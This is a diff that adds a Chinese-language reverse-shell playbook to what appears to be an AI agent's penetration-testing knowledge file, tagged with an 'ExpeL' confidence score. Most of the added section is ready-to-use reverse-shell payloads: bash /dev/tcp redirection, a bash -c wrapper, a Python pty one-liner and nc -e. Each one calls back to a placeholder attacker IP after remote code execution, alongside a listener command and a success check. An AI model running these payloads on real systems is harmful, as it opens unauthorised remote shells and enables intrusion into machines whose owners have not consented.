@@ -198,3 +198,31 @@ echo -n "<ENCODED_HEX>" | xxd -r -p | base64 -d
 ### 4. 作业红线
 - 严禁执行具有破坏性、覆盖性或不可逆的命令（如 `rm`、`mkfs`、系统关机重启等）；探测必须以只读命令（`id`, `whoami`, `uname -a`）为唯一验收标准。
 
+---
+
+## 反向 Shell 与命令通道建立 (Reverse Shell Playbook) <a id="reverse-shell"></a>
+`[ExpeL Confidence: 3 | Hits: 1]`
+
+### 1. 适用场景
+- 已通过 RCE 触发命令执行，但目标为无回显盲注（Blind RCE）或需要建立持久审计通道；
+- 宿主执行环境需建立监听（`nc -lvnp <LPORT>`）。
+
+### 2. 标准可用 Payload (避免特殊字符被截断)
+```bash
+# 1. 经典 Bash 交互重定向 (推荐优先尝试)
+bash -i >& /dev/tcp/<ATTACKER_IP>/<LPORT> 0>&1
+
+# 2. 避免尖括号与 URL 编码冲突的 sh -c 包装
+bash -c 'bash -i >& /dev/tcp/<ATTACKER_IP>/<LPORT> 0>&1'
+
+# 3. Python3 伪终端派生 (支持交互式特权提升)
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("<ATTACKER_IP>",<LPORT>));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty;pty.spawn("/bin/bash")'
+
+# 4. 经典 Netcat (带 -e 参数支持时)
+nc -e /bin/bash <ATTACKER_IP> <LPORT>
+```
+
+### 3. 验证判据 (Oracle)
+- 本地监听端口接收到连接，执行 `whoami` 或 `id` 获得有效命令行回显。
+
+
